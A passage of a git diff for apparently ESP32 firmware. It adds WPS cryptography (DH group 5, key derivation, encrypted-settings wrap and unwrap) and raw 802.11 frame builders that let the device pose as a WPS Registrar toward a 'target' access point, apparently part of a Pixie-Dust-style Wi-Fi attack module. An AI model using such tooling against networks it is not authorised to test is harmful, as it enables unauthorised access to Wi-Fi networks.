++/* wps_crypto.c - DH group 5 (RFC 3526) + WPS KDF, backed by mbedTLS. */
++#include "wps_crypto.h"
++#include <string.h>
++/* mbedTLS 4.x (IDF 6.1): md-HMAC, bignum and aes are private identifiers. */
++#include "mbedtls/md.h"
++#include "mbedtls/bignum.h"
++#include "mbedtls/aes.h"
++#include "esp_random.h"
++#include "esp_log.h"
++#if __has_include(<psa/crypto.h>)
++#  include <psa/crypto.h>
++#  define HAVE_PSA 1
++#endif
++
++static const char *CTAG = "wpscrypto";
++
++/* RFC 3526 group 5, 1536-bit MODP. Generator is 2. */
++static const uint8_t dh_p[WPS_DH_LEN] = {
++	0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
++	0xC9, 0x0F, 0xDA, 0xA2, 0x21, 0x68, 0xC2, 0x34,
++	0xC4, 0xC6, 0x62, 0x8B, 0x80, 0xDC, 0x1C, 0xD1,
++	0x29, 0x02, 0x4E, 0x08, 0x8A, 0x67, 0xCC, 0x74,
++	0x02, 0x0B, 0xBE, 0xA6, 0x3B, 0x13, 0x9B, 0x22,
++	0x51, 0x4A, 0x08, 0x79, 0x8E, 0x34, 0x04, 0xDD,
++	0xEF, 0x95, 0x19, 0xB3, 0xCD, 0x3A, 0x43, 0x1B,
++	0x30, 0x2B, 0x0A, 0x6D, 0xF2, 0x5F, 0x14, 0x37,
++	0x4F, 0xE1, 0x35, 0x6D, 0x6D, 0x51, 0xC2, 0x45,
++	0xE4, 0x85, 0xB5, 0x76, 0x62, 0x5E, 0x7E, 0xC6,
++	0xF4, 0x4C, 0x42, 0xE9, 0xA6, 0x37, 0xED, 0x6B,
++	0x0B, 0xFF, 0x5C, 0xB6, 0xF4, 0x06, 0xB7, 0xED,
++	0xEE, 0x38, 0x6B, 0xFB, 0x5A, 0x89, 0x9F, 0xA5,
++	0xAE, 0x9F, 0x24, 0x11, 0x7C, 0x4B, 0x1F, 0xE6,
++	0x49, 0x28, 0x66, 0x51, 0xEC, 0xE4, 0x5B, 0x3D,
++	0xC2, 0x00, 0x7C, 0xB8, 0xA1, 0x63, 0xBF, 0x05,
++	0x98, 0xDA, 0x48, 0x36, 0x1C, 0x55, 0xD3, 0x9A,
++	0x69, 0x16, 0x3F, 0xA8, 0xFD, 0x24, 0xCF, 0x5F,
++	0x83, 0x65, 0x5D, 0x23, 0xDC, 0xA3, 0xAD, 0x96,
++	0x1C, 0x62, 0xF3, 0x56, 0x20, 0x85, 0x52, 0xBB,
++	0x9E, 0xD5, 0x29, 0x07, 0x70, 0x96, 0x96, 0x6D,
++	0x67, 0x0C, 0x35, 0x4E, 0x4A, 0xBC, 0x98, 0x04,
++	0xF1, 0x74, 0x6C, 0x08, 0xCA, 0x23, 0x73, 0x27,
++	0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF
++};
++
++void wps_sha256(const uint8_t *msg, size_t len, uint8_t out[32])
++{
++    const mbedtls_md_info_t *info = mbedtls_md_info_from_type(MBEDTLS_MD_SHA256);
++    if (!info) { ESP_LOGE(CTAG, "no SHA256 md_info"); memset(out, 0, 32); return; }
++    int rc = mbedtls_md(info, msg, len, out);
++    if (rc) { ESP_LOGE(CTAG, "mbedtls_md failed: -0x%04x", -rc); memset(out, 0, 32); }
++}
++
++void wps_hmac_sha256(const uint8_t *key, size_t klen,
++                     const uint8_t *msg, size_t mlen, uint8_t out[32])
++{
++    const mbedtls_md_info_t *info = mbedtls_md_info_from_type(MBEDTLS_MD_SHA256);
++    if (!info) { ESP_LOGE(CTAG, "no SHA256 md_info"); memset(out, 0, 32); return; }
++    int rc = mbedtls_md_hmac(info, key, klen, msg, mlen, out);
++    if (rc) { ESP_LOGE(CTAG, "md_hmac failed: -0x%04x", -rc); memset(out, 0, 32); }
++}
++
++/*
++ * One-shot only. mbedtls_md_setup(ctx, info, hmac=1) - the multipart HMAC path -
++ * returns PSA_ERROR_INVALID_ARGUMENT (-135) in IDF 6.1's TF-PSA-Crypto, so the
++ * segments are concatenated and hashed in a single call instead. The one-shot
++ * mbedtls_md_hmac() works and is covered by the boot self-test.
++ */
++void wps_hmac_sha256_v(const uint8_t *key, size_t klen, size_t n,
++                       const uint8_t *const *msg, const size_t *mlen, uint8_t out[32])
++{
++    static uint8_t buf[2048];          /* M1 || M2 is the largest input (~800 B) */
++    size_t total = 0;
++
++    memset(out, 0, 32);
++    for (size_t i = 0; i < n; i++) total += mlen[i];
++    if (total > sizeof buf) {
++        ESP_LOGE(CTAG, "hmac input %u B exceeds %u B buffer",
++                 (unsigned)total, (unsigned)sizeof buf);
++        return;
++    }
++
++    size_t off = 0;
++    for (size_t i = 0; i < n; i++) {
++        if (!mlen[i]) continue;
++        memcpy(buf + off, msg[i], mlen[i]);
++        off += mlen[i];
++    }
++    wps_hmac_sha256(key, klen, buf, off, out);
++}
++
++bool wps_dh_generate(wps_dh_t *dh)
++{
++    mbedtls_mpi p, g, x, y;
++    bool ok = false;
++
++    mbedtls_mpi_init(&p); mbedtls_mpi_init(&g);
++    mbedtls_mpi_init(&x); mbedtls_mpi_init(&y);
++
++    esp_fill_random(dh->privkey, WPS_DH_LEN);
++    dh->privkey[0] &= 0x7f;              /* keep it below p */
++    if (dh->privkey[WPS_DH_LEN - 1] == 0) dh->privkey[WPS_DH_LEN - 1] = 1;
++
++    if (mbedtls_mpi_read_binary(&p, dh_p, WPS_DH_LEN) == 0 &&
++        mbedtls_mpi_lset(&g, 2) == 0 &&
++        mbedtls_mpi_read_binary(&x, dh->privkey, WPS_DH_LEN) == 0 &&
++        mbedtls_mpi_exp_mod(&y, &g, &x, &p, NULL) == 0 &&
++        mbedtls_mpi_write_binary(&y, dh->pubkey, WPS_DH_LEN) == 0) {
++        ok = true;
++    }
++
++    mbedtls_mpi_free(&p); mbedtls_mpi_free(&g);
++    mbedtls_mpi_free(&x); mbedtls_mpi_free(&y);
++    return ok;
++}
++
++bool wps_dh_shared(const wps_dh_t *dh, const uint8_t *peer_pub,
++                   uint8_t shared_out[WPS_DH_LEN])
++{
++    mbedtls_mpi p, x, pub, s;
++    bool ok = false;
++
++    mbedtls_mpi_init(&p); mbedtls_mpi_init(&x);
++    mbedtls_mpi_init(&pub); mbedtls_mpi_init(&s);
++
++    if (mbedtls_mpi_read_binary(&p, dh_p, WPS_DH_LEN) == 0 &&
++        mbedtls_mpi_read_binary(&x, dh->privkey, WPS_DH_LEN) == 0 &&
++        mbedtls_mpi_read_binary(&pub, peer_pub, WPS_DH_LEN) == 0 &&
++        mbedtls_mpi_exp_mod(&s, &pub, &x, &p, NULL) == 0 &&
++        /* write_binary with a fixed width zero-pads on the left, which is the
++         * zeropad-to-192 the WPS spec requires before hashing */
++        mbedtls_mpi_write_binary(&s, shared_out, WPS_DH_LEN) == 0) {
++        ok = true;
++    }
++
++    mbedtls_mpi_free(&p); mbedtls_mpi_free(&x);
++    mbedtls_mpi_free(&pub); mbedtls_mpi_free(&s);
++    return ok;
++}
++
++static void put_be32(uint8_t *p, uint32_t v)
++{
++    p[0] = (uint8_t)(v >> 24); p[1] = (uint8_t)(v >> 16);
++    p[2] = (uint8_t)(v >> 8);  p[3] = (uint8_t)v;
++}
++
++void px_wps_kdf(const uint8_t key[32], const char *label, uint8_t *out, size_t out_len)
++{
++    uint8_t i_buf[4], key_bits[4], hash[32];
++    const uint8_t *addr[3];
++    size_t len[3];
++
++    put_be32(key_bits, (uint32_t)(out_len * 8));
++    addr[0] = i_buf;              len[0] = 4;
++    addr[1] = (const uint8_t *)label; len[1] = strlen(label);
++    addr[2] = key_bits;           len[2] = 4;
++
++    int iter = (int)((out_len + 31) / 32);
++    uint8_t *o = out;
++    size_t left = out_len;
++
++    for (int i = 1; i <= iter; i++) {
++        put_be32(i_buf, (uint32_t)i);
++        wps_hmac_sha256_v(key, 32, 3, addr, len, hash);
++        size_t n = (left < 32) ? left : 32;
++        memcpy(o, hash, n);
++        o += n; left -= n;
++    }
++}
++
++void px_wps_derive_keys(const uint8_t dh_shared[WPS_DH_LEN],
++                     const uint8_t n_e[16], const uint8_t mac_e[6], const uint8_t n_r[16],
++                     uint8_t authkey[32], uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                     uint8_t emsk[WPS_EMSK_LEN])
++{
++    uint8_t dhkey[32], kdk[32], keys[32 + WPS_KEYWRAPKEY_LEN + WPS_EMSK_LEN];
++    const uint8_t *addr[3];
++    size_t len[3];
++
++    wps_sha256(dh_shared, WPS_DH_LEN, dhkey);
++
++    addr[0] = n_e;   len[0] = 16;
++    addr[1] = mac_e; len[1] = 6;
++    addr[2] = n_r;   len[2] = 16;
++    wps_hmac_sha256_v(dhkey, sizeof dhkey, 3, addr, len, kdk);
++
++    px_wps_kdf(kdk, "Wi-Fi Easy and Secure Key Derivation", keys, sizeof keys);
++
++    memcpy(authkey,    keys,      32);
++    memcpy(keywrapkey, keys + 32, WPS_KEYWRAPKEY_LEN);
++    memcpy(emsk,       keys + 32 + WPS_KEYWRAPKEY_LEN, WPS_EMSK_LEN);
++}
++
++bool wps_decrypt_settings(const uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                          const uint8_t authkey[32],
++                          const uint8_t *data, size_t len,
++                          uint8_t *out, size_t *out_len)
++{
++    if (len < 32 || (len - 16) % 16 != 0) return false;
++
++    mbedtls_aes_context aes;
++    uint8_t iv[16];
++    memcpy(iv, data, 16);
++
++    mbedtls_aes_init(&aes);
++    if (mbedtls_aes_setkey_dec(&aes, keywrapkey, 128) != 0) {
++        mbedtls_aes_free(&aes);
++        return false;
++    }
++    size_t body = len - 16;
++    if (mbedtls_aes_crypt_cbc(&aes, MBEDTLS_AES_DECRYPT, body, iv,
++                              data + 16, out) != 0) {
++        mbedtls_aes_free(&aes);
++        return false;
++    }
++    mbedtls_aes_free(&aes);
++
++    /* strip PKCS#5-style padding used by WPS */
++    uint8_t pad = out[body - 1];
++    if (pad == 0 || pad > 16 || pad > body) return false;
++    for (size_t i = 0; i < pad; i++)
++        if (out[body - 1 - i] != pad) return false;
++
++    size_t plain = body - pad;
++
++    /*
++     * The plaintext ends with a Key Wrap Authenticator TLV
++     * (0x101e, len 8) computed over everything before it.
++     */
++    if (plain >= 12) {
++        const uint8_t *kwa = out + plain - 12;
++        if (kwa[0] == 0x10 && kwa[1] == 0x1e && kwa[2] == 0x00 && kwa[3] == 0x08) {
++            uint8_t hash[32];
++            wps_hmac_sha256(authkey, 32, out, plain - 12, hash);
++            if (memcmp(hash, kwa + 4, 8) != 0) return false;   /* tampered */
++            plain -= 12;                                        /* hand back TLVs only */
++        }
++    }
++
++    *out_len = plain;
++    return true;
++}
++
++bool wps_encrypt_settings(const uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                          const uint8_t authkey[32],
++                          const uint8_t *tlvs, size_t tlvs_len,
++                          uint8_t *out, size_t cap, size_t *out_len)
++{
++    /* plaintext = tlvs || KWA-TLV, then PKCS#5 padded to the AES block size */
++    size_t plain_len = tlvs_len + 12;
++    size_t pad = 16 - (plain_len % 16);
++    size_t total = 16 + plain_len + pad;          /* IV + ciphertext */
++    if (total > cap) return false;
++
++    static uint8_t buf[256];
++    if (plain_len + pad > sizeof buf) return false;
++
++    memcpy(buf, tlvs, tlvs_len);
++
++    uint8_t hash[32];
++    wps_hmac_sha256(authkey, 32, tlvs, tlvs_len, hash);
++    uint8_t *k = buf + tlvs_len;
++    k[0] = 0x10; k[1] = 0x1e; k[2] = 0x00; k[3] = 0x08;
++    memcpy(k + 4, hash, 8);
++
++    for (size_t i = 0; i < pad; i++) buf[plain_len + i] = (uint8_t)pad;
++
++    uint8_t iv[16];
++    esp_fill_random(iv, 16);
++    memcpy(out, iv, 16);
++
++    mbedtls_aes_context aes;
++    mbedtls_aes_init(&aes);
++    bool ok = mbedtls_aes_setkey_enc(&aes, keywrapkey, 128) == 0 &&
++              mbedtls_aes_crypt_cbc(&aes, MBEDTLS_AES_ENCRYPT, plain_len + pad,
++                                    iv, buf, out + 16) == 0;
++    mbedtls_aes_free(&aes);
++    if (!ok) return false;
++
++    *out_len = total;
++    return true;
++}
++
++bool wps_crypto_init(void)
++{
++#ifdef HAVE_PSA
++    /* TF-PSA-Crypto routes parts of the legacy md layer through PSA, which
++     * does nothing until the PSA core is initialised. */
++    /* On classic mbedTLS (Bruce/IDF 5.x) the legacy md/mpi/aes APIs work without PSA, so a PSA init
++     * failure here is not fatal — the one-shot HMAC path this module uses never touches PSA. */
++    psa_status_t st = psa_crypto_init();
++    if (st != PSA_SUCCESS) ESP_LOGW(CTAG, "psa_crypto_init: %d (legacy md still works)", (int)st);
++    else ESP_LOGI(CTAG, "psa_crypto_init ok");
++#else
++    ESP_LOGI(CTAG, "no PSA header; using legacy md only");
++#endif
++    return true;
++}
++
++bool wps_crypto_selftest(void)
++{
++    /* RFC 4231 test case 2 */
++    static const uint8_t key[] = { 'J','e','f','e' };
++    static const char *data = "what do ya want for nothing?";
++    static const uint8_t want[32] = {
++        0x5b,0xdc,0xc1,0x46,0xbf,0x60,0x75,0x4e,0x6a,0x04,0x24,0x26,0x08,0x95,0x75,0xc7,
++        0x5a,0x00,0x3f,0x08,0x9d,0x27,0x39,0x83,0x9d,0xec,0x58,0xb9,0x64,0xec,0x38,0x43
++    };
++    uint8_t got[32];
++
++    /* exercise the segmented path too - the previous self-test only covered
++     * the one-shot call, so the broken multipart path slipped through */
++    const uint8_t *seg[3] = { (const uint8_t *)data, (const uint8_t *)data + 4,
++                              (const uint8_t *)data + 10 };
++    size_t seglen[3] = { 4, 6, strlen(data) - 10 };
++    wps_hmac_sha256_v(key, sizeof key, 3, seg, seglen, got);
++    if (memcmp(got, want, 32) != 0) {
++        ESP_LOGE(CTAG, "HMAC-SHA256 VECTOR self-test FAILED - got:");
++        ESP_LOG_BUFFER_HEX_LEVEL(CTAG, got, 32, ESP_LOG_ERROR);
++        return false;
++    }
++
++    wps_hmac_sha256(key, sizeof key, (const uint8_t *)data, strlen(data), got);
++    if (memcmp(got, want, 32) != 0) {
++        ESP_LOGE(CTAG, "HMAC-SHA256 SELF-TEST FAILED - got:");
++        ESP_LOG_BUFFER_HEX_LEVEL(CTAG, got, 32, ESP_LOG_ERROR);
++        return false;
++    }
++    ESP_LOGI(CTAG, "HMAC-SHA256 self-test PASS");
++    return true;
++}
+diff --git a/src/modules/wifi/pixie/wps_crypto.h b/src/modules/wifi/pixie/wps_crypto.h
+new file mode 100644
+index 00000000..eab40345
+--- /dev/null
++++ b/src/modules/wifi/pixie/wps_crypto.h
+@@ -0,0 +1,66 @@
++/* wps_crypto.h - DH group 5, WPS key derivation and encrypted-settings unwrap. */
++#pragma once
++#include <stdbool.h>
++#include <stddef.h>
++#include <stdint.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++#define WPS_DH_LEN         192
++#define WPS_KEYWRAPKEY_LEN  16
++#define WPS_EMSK_LEN        32
++
++typedef struct {
++    uint8_t privkey[WPS_DH_LEN];
++    uint8_t pubkey[WPS_DH_LEN];   /* PKR, what we put in M2 */
++} wps_dh_t;
++
++/* Initialise the crypto backend (PSA core, where present) and verify
++ * HMAC-SHA256 against RFC 4231. Silent crypto failure produced garbage
++ * AuthKeys that looked like stack memory, so this is checked at boot. */
++bool wps_crypto_init(void);
++bool wps_crypto_selftest(void);
++
++void wps_sha256(const uint8_t *msg, size_t len, uint8_t out[32]);
++void wps_hmac_sha256(const uint8_t *key, size_t klen,
++                     const uint8_t *msg, size_t mlen, uint8_t out[32]);
++void wps_hmac_sha256_v(const uint8_t *key, size_t klen, size_t n,
++                       const uint8_t *const *msg, const size_t *mlen, uint8_t out[32]);
++
++bool wps_dh_generate(wps_dh_t *dh);
++bool wps_dh_shared(const wps_dh_t *dh, const uint8_t *peer_pub,
++                   uint8_t shared_out[WPS_DH_LEN]);
++
++void px_wps_kdf(const uint8_t key[32], const char *label, uint8_t *out, size_t out_len);
++
++/*
++ * DHKey = SHA-256(g^AB mod p)
++ * KDK   = HMAC-DHKey(N1 || EnrolleeMAC || N2)
++ * AuthKey || KeyWrapKey || EMSK = KDF(KDK, "Wi-Fi Easy and Secure Key Derivation")
++ */
++void px_wps_derive_keys(const uint8_t dh_shared[WPS_DH_LEN],
++                     const uint8_t n_e[16], const uint8_t mac_e[6], const uint8_t n_r[16],
++                     uint8_t authkey[32], uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                     uint8_t emsk[WPS_EMSK_LEN]);
++
++/* AES-128-CBC unwrap of an Encrypted Settings attribute (M5/M7). The IV is the
++ * first 16 bytes. Verifies the trailing Key Wrap Authenticator over the plaintext. */
++bool wps_decrypt_settings(const uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                          const uint8_t authkey[32],
++                          const uint8_t *data, size_t len,
++                          uint8_t *out, size_t *out_len);
++
++/*
++ * Build an Encrypted Settings value for M4/M6:
++ *   out = IV(16) || AES-128-CBC(KeyWrapKey, tlvs || KWA-TLV || PKCS#5 pad)
++ * where KWA = first 8 bytes of HMAC-AuthKey(tlvs).
++ */
++bool wps_encrypt_settings(const uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN],
++                          const uint8_t authkey[32],
++                          const uint8_t *tlvs, size_t tlvs_len,
++                          uint8_t *out, size_t cap, size_t *out_len);
++
++#ifdef __cplusplus
++}
++#endif
+diff --git a/src/modules/wifi/pixie/wps_reg.c b/src/modules/wifi/pixie/wps_reg.c
+new file mode 100644
+index 00000000..9612a9ea
+--- /dev/null
++++ b/src/modules/wifi/pixie/wps_reg.c
+@@ -0,0 +1,742 @@
++/* wps_reg.c - raw-802.11 WPS registrar exchange (see wps_reg.h). */
++#include "wps_reg.h"
++#include <string.h>
++#include "freertos/FreeRTOS.h"
++#include "freertos/task.h"
++#include "freertos/queue.h"
++#include "esp_wifi.h"
++#include "esp_log.h"
++#include "esp_random.h"
++#include "esp_mac.h"
++
++static const char *TAG = "wpsreg";
++
++/* ---------------- WPS attribute ids (from IDF wps_defs.h) ---------------- */
++#define ATTR_AUTH_TYPE_FLAGS   0x1004
++#define ATTR_AUTHENTICATOR     0x1005
++#define ATTR_CONFIG_METHODS    0x1008
++#define ATTR_CONFIG_ERROR      0x1009
++#define ATTR_CONN_TYPE_FLAGS   0x100d
++#define ATTR_CONN_TYPE         0x100c
++#define ATTR_ENCR_TYPE_FLAGS   0x1010
++#define ATTR_DEV_NAME          0x1011
++#define ATTR_DEV_PASSWORD_ID   0x1012
++#define ATTR_E_HASH1           0x1014
++#define ATTR_E_HASH2           0x1015
++#define ATTR_ENCR_SETTINGS     0x1018
++#define ATTR_ENROLLEE_NONCE    0x101a
++#define ATTR_MAC_ADDR          0x1020
++#define ATTR_MANUFACTURER      0x1021
++#define ATTR_MSG_TYPE          0x1022
++#define ATTR_MODEL_NAME        0x1023
++#define ATTR_MODEL_NUMBER      0x1024
++#define ATTR_NETWORK_KEY       0x1027
++#define ATTR_OS_VERSION        0x102d
++#define ATTR_PUBLIC_KEY        0x1032
++#define ATTR_REGISTRAR_NONCE   0x1039
++#define ATTR_REQUEST_TYPE      0x103a
++#define ATTR_RESPONSE_TYPE     0x103b
++#define ATTR_RF_BANDS          0x103c
++#define ATTR_SERIAL_NUMBER     0x1042
++#define ATTR_SSID              0x1045
++#define ATTR_UUID_E            0x1047
++#define ATTR_UUID_R            0x1048
++#define ATTR_VERSION           0x104a
++#define ATTR_ASSOC_STATE       0x1002
++#define ATTR_PRIMARY_DEV_TYPE  0x1054
++#define ATTR_AUTH_TYPE         0x1003
++#define ATTR_ENCR_TYPE         0x100f
++#define ATTR_KEY_WRAP_AUTH     0x101e
++#define ATTR_R_HASH1           0x103d
++#define ATTR_R_HASH2           0x103e
++#define ATTR_R_SNONCE1         0x103f
++#define ATTR_R_SNONCE2         0x1040
++
++#define WPS_M1 0x04
++#define WPS_M2 0x05
++#define WPS_M2D 0x06
++#define WPS_M3 0x07
++#define WPS_M4 0x08
++#define WPS_M5 0x09
++#define WPS_M6 0x0a
++#define WPS_M7 0x0b
++#define WPS_M8 0x0c
++
++#define WSC_Start 0x01
++#define WSC_ACK   0x02
++#define WSC_NACK  0x03
++#define WSC_MSG   0x04
++
++#define WPS_REQ_REGISTRAR  2
++#define WPS_RESP_REGISTRAR 2
++
++#define EAP_TYPE_IDENTITY 1
++#define EAP_TYPE_EXPANDED 254
++#define EAP_VENDOR_WFA_0 0x00
++#define EAP_VENDOR_WFA_1 0x37
++#define EAP_VENDOR_WFA_2 0x2a
++
++#define WSC_ID_REGISTRAR "WFA-SimpleConfig-Registrar-1-0"
++
++/* ---------------- small TLV writer ---------------- */
++typedef struct { uint8_t *b; size_t cap, len; } tlvw_t;
++
++static void w_raw(tlvw_t *w, const void *p, size_t n)
++{
++    if (w->len + n > w->cap) { w->len = w->cap + 1; return; }  /* mark overflow */
++    memcpy(w->b + w->len, p, n);
++    w->len += n;
++}
++static void w_be16(tlvw_t *w, uint16_t v) { uint8_t t[2] = { v >> 8, v & 0xff }; w_raw(w, t, 2); }
++static void tlv_bytes(tlvw_t *w, uint16_t id, const void *p, uint16_t n)
++{
++    w_be16(w, id); w_be16(w, n); w_raw(w, p, n);
++}
++static void tlv_u8(tlvw_t *w, uint16_t id, uint8_t v)  { tlv_bytes(w, id, &v, 1); }
++static void tlv_u16(tlvw_t *w, uint16_t id, uint16_t v)
++{
++    uint8_t t[2] = { v >> 8, v & 0xff }; tlv_bytes(w, id, t, 2);
++}
++static void tlv_str(tlvw_t *w, uint16_t id, const char *s)
++{
++    tlv_bytes(w, id, s, (uint16_t)strlen(s));
++}
++
++/* ---------------- TLV reader ---------------- */
++static const uint8_t *tlv_find(const uint8_t *b, size_t len, uint16_t id, uint16_t *out_len)
++{
++    size_t i = 0;
++    while (i + 4 <= len) {
++        uint16_t t = (uint16_t)((b[i] << 8) | b[i + 1]);
++        uint16_t l = (uint16_t)((b[i + 2] << 8) | b[i + 3]);
++        if (i + 4 + l > len) break;
++        if (t == id) { if (out_len) *out_len = l; return b + i + 4; }
++        i += 4 + l;
++    }
++    return NULL;
++}
++
++/* ---------------- RX plumbing ---------------- */
++#define RXBUF_MAX 1024
++typedef struct { uint16_t len; uint8_t data[RXBUF_MAX]; } rxpkt_t;
++
++static QueueHandle_t s_rxq;
++static uint8_t s_our_mac[6];
++static uint8_t s_bssid[6];
++
++static void promisc_cb(void *buf, wifi_promiscuous_pkt_type_t type)
++{
++    if (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA) return;
++    const wifi_promiscuous_pkt_t *p = (const wifi_promiscuous_pkt_t *)buf;
++    int len = p->rx_ctrl.sig_len;
++    if (len < 24 || len > RXBUF_MAX) return;
++
++    const uint8_t *f = p->payload;
++    /* addr1 = destination: only frames aimed at us, from our target */
++    if (memcmp(f + 4, s_our_mac, 6) != 0) return;
++    if (memcmp(f + 10, s_bssid, 6) != 0) return;
++
++    static rxpkt_t pkt;          /* callback context: keep it off the stack */
++    pkt.len = (uint16_t)len;
++    memcpy(pkt.data, f, len);
++    xQueueSend(s_rxq, &pkt, 0);
++}
++
++/* ---------------- frame builders ---------------- */
++static size_t build_auth_req(uint8_t *f, const uint8_t *bssid, const uint8_t *mac)
++{
++    size_t n = 0;
++    f[n++] = 0xb0; f[n++] = 0x00;            /* mgmt / authentication */
++    f[n++] = 0x00; f[n++] = 0x00;            /* duration */
++    memcpy(f + n, bssid, 6); n += 6;         /* addr1 DA  */
++    memcpy(f + n, mac,   6); n += 6;         /* addr2 SA  */
++    memcpy(f + n, bssid, 6); n += 6;         /* addr3 BSS */
++    f[n++] = 0x00; f[n++] = 0x00;            /* seq ctl   */
++    f[n++] = 0x00; f[n++] = 0x00;            /* alg: open */
++    f[n++] = 0x01; f[n++] = 0x00;            /* seq 1     */
++    f[n++] = 0x00; f[n++] = 0x00;            /* status 0  */
++    return n;
++}
++
++static size_t build_assoc_req(uint8_t *f, const uint8_t *bssid, const uint8_t *mac,
++                              const char *ssid)
++{
++    size_t n = 0;
++    f[n++] = 0x00; f[n++] = 0x00;            /* mgmt / assoc request */
++    f[n++] = 0x00; f[n++] = 0x00;
++    memcpy(f + n, bssid, 6); n += 6;
++    memcpy(f + n, mac,   6); n += 6;
++    memcpy(f + n, bssid, 6); n += 6;
++    f[n++] = 0x00; f[n++] = 0x00;            /* seq ctl */
++
++    f[n++] = 0x31; f[n++] = 0x04;            /* cap: ESS | privacy | short slot */
++    f[n++] = 0x0a; f[n++] = 0x00;            /* listen interval */
++
++    size_t sl = strlen(ssid);
++    f[n++] = 0x00; f[n++] = (uint8_t)sl;     /* SSID IE */
++    memcpy(f + n, ssid, sl); n += sl;
++
++    f[n++] = 0x01; f[n++] = 0x04;            /* supported rates */
++    f[n++] = 0x82; f[n++] = 0x84; f[n++] = 0x8b; f[n++] = 0x96;
++    f[n++] = 0x32; f[n++] = 0x04;            /* extended rates */
++    f[n++] = 0x0c; f[n++] = 0x12; f[n++] = 0x18; f[n++] = 0x60;
++
++    /* WPS IE announcing we are a Registrar */
++    uint8_t wps[32];
++    tlvw_t w = { wps, sizeof wps, 0 };
++    tlv_u8(&w, ATTR_VERSION, 0x10);
++    tlv_u8(&w, ATTR_REQUEST_TYPE, WPS_REQ_REGISTRAR);
++
++    f[n++] = 0xdd;                            /* vendor specific */
++    f[n++] = (uint8_t)(4 + w.len);
++    f[n++] = 0x00; f[n++] = 0x50; f[n++] = 0xf2; f[n++] = 0x04;   /* WFA WPS */
++    memcpy(f + n, wps, w.len); n += w.len;
++    return n;
++}
++
++/* 802.11 data frame (ToDS) carrying LLC/SNAP + EAPOL */
++static size_t build_eapol(uint8_t *f, const uint8_t *bssid, const uint8_t *mac,
++                          const uint8_t *eapol, size_t eapol_len)
++{
++    size_t n = 0;
++    f[n++] = 0x08; f[n++] = 0x01;            /* data, ToDS */
++    f[n++] = 0x00; f[n++] = 0x00;
++    memcpy(f + n, bssid, 6); n += 6;         /* addr1 = BSSID (RA) */
++    memcpy(f + n, mac,   6); n += 6;         /* addr2 = SA        */
++    memcpy(f + n, bssid, 6); n += 6;         /* addr3 = DA        */
++    f[n++] = 0x00; f[n++] = 0x00;            /* seq ctl */
++
++    static const uint8_t snap[8] = { 0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8e };
++    memcpy(f + n, snap, 8); n += 8;
++    memcpy(f + n, eapol, eapol_len); n += eapol_len;
++    return n;
++}
++
++static size_t build_eapol_start(uint8_t *e)
++{
++    e[0] = 0x01;             /* version */
++    e[1] = 0x01;             /* EAPOL-Start */
++    e[2] = 0x00; e[3] = 0x00;
++    return 4;
++}
++
++static size_t build_eap_identity_resp(uint8_t *e, uint8_t eap_id)
++{
++    const char *id = WSC_ID_REGISTRAR;
++    size_t idl = strlen(id);
++    size_t eap_len = 5 + idl;
++
++    e[0] = 0x01;                              /* EAPOL version */
++    e[1] = 0x00;                              /* EAP packet    */
++    e[2] = (uint8_t)(eap_len >> 8); e[3] = (uint8_t)eap_len;
++    e[4] = 0x02;                              /* EAP Response  */
++    e[5] = eap_id;
++    e[6] = (uint8_t)(eap_len >> 8); e[7] = (uint8_t)eap_len;
++    e[8] = EAP_TYPE_IDENTITY;
++    memcpy(e + 9, id, idl);
++    return 4 + eap_len;
++}
++
++/* EAP-Response / Expanded(WSC) carrying a WPS message */
++static size_t build_eap_wsc(uint8_t *e, uint8_t eap_id, uint8_t opcode,
++                            const uint8_t *wps, size_t wps_len)
++{
++    size_t eap_len = 5 + 7 + 2 + wps_len;     /* hdr + expanded + op/flags + body */
++    e[0] = 0x01; e[1] = 0x00;
++    e[2] = (uint8_t)(eap_len >> 8); e[3] = (uint8_t)eap_len;
++    e[4] = 0x02;                              /* Response */
++    e[5] = eap_id;
++    e[6] = (uint8_t)(eap_len >> 8); e[7] = (uint8_t)eap_len;
++    e[8] = EAP_TYPE_EXPANDED;
++    e[9]  = EAP_VENDOR_WFA_0; e[10] = EAP_VENDOR_WFA_1; e[11] = EAP_VENDOR_WFA_2;
++    e[12] = 0x00; e[13] = 0x00; e[14] = 0x00; e[15] = 0x01;  /* vendor type WSC */
++    e[16] = opcode;
++    e[17] = 0x00;                             /* flags: no fragmentation */
++    memcpy(e + 18, wps, wps_len);
++    return 4 + eap_len;
++}
++
++/* ---------------- M2 ---------------- */
++static size_t build_m2(wpsr_session_t *s, const uint8_t *m1, size_t m1_len,
++                       uint8_t *out, size_t cap)
++{
++    tlvw_t w = { out, cap, 0 };
++
++    tlv_u8 (&w, ATTR_VERSION, 0x10);
++    tlv_u8 (&w, ATTR_MSG_TYPE, WPS_M2);
++    tlv_bytes(&w, ATTR_ENROLLEE_NONCE, s->e_nonce, 16);
++    tlv_bytes(&w, ATTR_REGISTRAR_NONCE, s->r_nonce, 16);
++    tlv_bytes(&w, ATTR_UUID_R, s->uuid_r, 16);
++    tlv_bytes(&w, ATTR_PUBLIC_KEY, s->dh.pubkey, WPS_DH_LEN);
++    tlv_u16(&w, ATTR_AUTH_TYPE_FLAGS, 0x003f);
++    tlv_u16(&w, ATTR_ENCR_TYPE_FLAGS, 0x000f);
++    tlv_u8 (&w, ATTR_CONN_TYPE_FLAGS, 0x01);
++    tlv_u16(&w, ATTR_CONFIG_METHODS, 0x018c);
++    tlv_str(&w, ATTR_MANUFACTURER, "Espressif");
++    tlv_str(&w, ATTR_MODEL_NAME, "ESP32-S3");
++    tlv_str(&w, ATTR_MODEL_NUMBER, "1");
++    tlv_str(&w, ATTR_SERIAL_NUMBER, "1");
++    {
++        /* primary device type: category 1 (computer), WFA OUI, sub 1 */
++        uint8_t pdt[8] = { 0x00, 0x01, 0x00, 0x50, 0xf2, 0x04, 0x00, 0x01 };
